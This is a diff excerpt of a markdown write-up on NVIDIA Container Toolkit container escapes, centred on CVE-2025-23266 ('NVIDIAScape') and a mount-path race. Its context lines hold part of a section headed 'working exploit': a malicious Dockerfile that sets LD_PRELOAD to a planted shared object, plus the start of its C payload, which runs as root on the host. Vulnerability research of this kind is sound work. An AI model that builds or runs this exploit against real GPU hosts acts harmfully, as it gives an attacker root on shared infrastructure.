@@ -13,6 +13,7 @@ container from an attacker-chosen image** on a vulnerable GPU node.
 ## 1. NVIDIAScape — CVE-2025-23266 (LD_PRELOAD OCI-hook inheritance)
 
 ### Mechanism
+
 The `enable-cuda-compat` (`nvidia-ctk ... createContainer`) hook runs **on the host as root** but
 inherits environment variables from the container image — including `LD_PRELOAD`. The hook's working
 directory is the **container's** filesystem, so `LD_PRELOAD=/proc/self/cwd/poc.so` makes the privileged
@@ -24,12 +25,14 @@ Three-line Dockerfile, CVSS 9.0.
   so attacker env no longer leaks in). Reported at Pwn2Own Berlin (May 2025), disclosed Jul 2025.
 
 ### Working exploit
+
 `scripts/nvidiascape_build.sh --cmd '<cmd>'` builds and (optionally) runs this. The image:
 ```dockerfile
 FROM busybox
 ENV LD_PRELOAD=/proc/self/cwd/poc.so
 ADD poc.so /poc.so
 ```
+
 `poc.so` (constructor fires when the privileged hook loads it on the host):
 ```c
 /* gcc -shared -fPIC -o poc.so poc.c   (no libs needed) */
@@ -66,6 +69,7 @@ exposed.
 - Not affected: **CDI mode** (Container Device Interface). Migrating to CDI is the structural mitigation.
 
 ### Exploitation shape
+
 A malicious image whose mount-source path is swapped (symlink/dir race) during NCT setup so the host
 root or a host socket lands inside the container; then:
 ```bash
